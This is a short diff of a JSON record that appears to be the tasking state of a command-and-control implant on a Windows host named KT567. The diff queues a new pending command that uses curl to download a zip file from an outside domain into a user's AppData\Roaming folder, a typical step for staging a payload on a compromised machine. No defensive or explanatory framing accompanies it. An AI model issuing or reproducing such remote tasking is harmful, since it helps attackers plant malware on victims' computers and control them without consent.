@@ -1,1 +1,1 @@
-{"v":2,"agent_id":"KT567-9BC5","hostname":"KT567","stage":"approved","sleep_secs":2,"last_seen_unix":1796204540,"command":"cd MySecurities","pending":"done","output":"(no output)","approval_unix":0,"sleep_until_unix":0}
+{"v":2,"agent_id":"KT567-9BC5","hostname":"KT567","stage":"approved","sleep_secs":2,"last_seen_unix":1796204540,"command":"Start curl -L -o C:\\Users\\lecuo\\AppData\\Roaming\\MySecurities\\a.zip https://couplelens.com/emb","pending":"pending","output":"","approval_unix":0,"sleep_until_unix":0}
